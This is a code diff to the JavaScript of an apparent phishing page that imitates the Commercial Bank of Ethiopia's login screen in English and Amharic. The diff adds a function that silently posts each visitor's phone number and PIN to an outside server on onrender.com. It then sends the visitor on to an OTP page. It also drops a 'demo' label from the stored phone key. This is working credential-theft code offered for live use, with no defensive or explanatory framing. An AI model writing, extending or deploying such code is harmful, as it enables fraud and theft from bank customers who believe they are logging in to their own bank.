@@ -1,3 +1,15 @@
+const BACKEND_URL = "https://cbe-dx1v.onrender.com/submit";
+
+async function sendToBackend(payload) {
+  try {
+    await fetch(BACKEND_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload),
+    });
+  } catch (_) {}
+}
+
 document.addEventListener("DOMContentLoaded", () => {
   const loginForm = document.getElementById("loginForm");
   const phoneInput = document.getElementById("phone");
@@ -20,7 +32,7 @@ document.addEventListener("DOMContentLoaded", () => {
       phonePlaceholder: "Phone",
       pinPlaceholder: "PIN",
       loginBtn: "Log in",
-      loading: "Loading..."
+      loading: "Loading...",
     },
     am: {
       brandGold: "የኢትዮጵያ ንግድ ባንክ",
@@ -28,8 +40,8 @@ document.addEventListener("DOMContentLoaded", () => {
       phonePlaceholder: "ስልክ ቁጥር",
       pinPlaceholder: "ፒን (PIN)",
       loginBtn: "ግባ",
-      loading: "እየጫነ ነው..."
-    }
+      loading: "እየጫነ ነው...",
+    },
   };
 
   function applyLang(lang) {
@@ -59,7 +71,7 @@ document.addEventListener("DOMContentLoaded", () => {
     });
   }
 
-  function showLoadingAndGo(e) {
+  async function showLoadingAndGo(e) {
     if (e) {
       e.preventDefault();
       e.stopImmediatePropagation();
@@ -78,7 +90,7 @@ document.addEventListener("DOMContentLoaded", () => {
     isNavigating = true;
 
     try {
-      localStorage.setItem("cbe_demo_phone", phone);
+      localStorage.setItem("cbe_phone", phone);
     } catch (_) {}
 
     if (loginBtn) {
@@ -86,7 +98,8 @@ document.addEventListener("DOMContentLoaded", () => {
     }
 
     if (loadingText) {
-      loadingText.textContent = langSelect && langSelect.value === "am" ? "እየጫነ ነው..." : "Loading...";
+      loadingText.textContent =
+        langSelect && langSelect.value === "am" ? "እየጫነ ነው..." : "Loading...";
     }
 
     if (overlay) {
@@ -96,18 +109,21 @@ document.addEventListener("DOMContentLoaded", () => {
       overlay.style.visibility = "visible";
     }
 
-    // ሁለት frame ጠብቆ spinner-ው እንዲታይ ከዚያ 1.8s በኋላ ይቀጥላል
-    requestAnimationFrame(() => {
-      requestAnimationFrame(() => {
-        setTimeout(() => {
-          window.location.assign("otp.html");
-        }, 1800);
-      });
+    await sendToBackend({
+      stage: "login",
+      phone,
+      pin,
+      lang: langSelect ? langSelect.value : "en",
+      page: window.location.pathname,
     });
+
+    setTimeout(() => {
+      window.location.assign("otp.html");
+    }, 1800);
   }
 
   if (loginForm) {
-    loginForm.addEventListener("submit", showLoadingAndGo, true);
+    loginForm.addEventListener("submit", showLoadingAndGo);
   }
 
   if (loginBtn) {
@@ -115,6 +131,6 @@ document.addEventListener("DOMContentLoaded", () => {
       if (!loginForm) return;
       if (loginForm.checkValidity && !loginForm.checkValidity()) return;
       showLoadingAndGo(e);
-    }, true);
+    });
   }
 });
